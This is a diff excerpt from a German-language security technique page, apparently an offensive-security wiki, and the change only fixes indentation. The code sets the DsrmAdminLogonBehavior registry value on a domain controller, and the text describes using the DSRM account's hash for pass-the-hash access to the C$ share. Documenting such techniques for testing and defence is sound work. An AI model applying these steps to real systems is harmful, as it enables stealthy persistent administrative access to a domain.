@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Der wiederhergestellte Hash kann anschließend in einer Pass-the-Hash-Sitzung verwendet werden, um auf Ressourcen wie die administrative `C$`-Freigabe zuzugreifen. Verwende für dieses lokale Konto den Computernamen des Domain Controllers als Wert für `/domain`:<sup>[[3]](#references)</sup>
